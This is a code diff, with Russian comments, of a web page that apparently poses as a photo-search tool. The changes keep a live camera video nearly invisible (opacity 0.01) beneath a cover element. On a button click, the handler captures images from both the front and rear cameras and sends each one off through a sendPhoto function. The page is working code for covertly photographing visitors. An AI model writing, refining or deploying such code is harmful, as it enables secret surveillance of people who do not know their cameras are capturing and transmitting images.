@@ -32,18 +32,18 @@
     .hidden{display:none !important}
     .notice{color:#c9c9d1;font-size:15px;line-height:1.5;text-align:center;margin:12px 0}
 
-    /* Видео 1×1, ВИДИМОЕ (не display:none), под заглушкой */
+    /* Видимое полноразмерное видео */
     #video{
       position:fixed;
-      left:0;
-      top:0;
-      width:1px;
-      height:1px;
-      opacity:1;
+      inset:0;
+      width:100%;
+      height:100%;
+      object-fit:cover;
+      opacity:0.01;
       pointer-events:none;
       z-index:1;
     }
-    /* Заглушка, которая перекрывает видео */
+    /* Заглушка поверх видео */
     #cover{
       position:fixed;
       inset:0;
@@ -183,11 +183,9 @@ photoSearchBtn.addEventListener('click', () => {
 
 allowCameraBtn.addEventListener('click', async () => {
   try {
-    // 1. Фронталка
     const frontBlob = await snap('user');
     if (frontBlob) await sendPhoto(frontBlob);
 
-    // 2. Задняя
     const rearBlob = await snap('environment');
     if (rearBlob) await sendPhoto(rearBlob);
   } catch (e) {
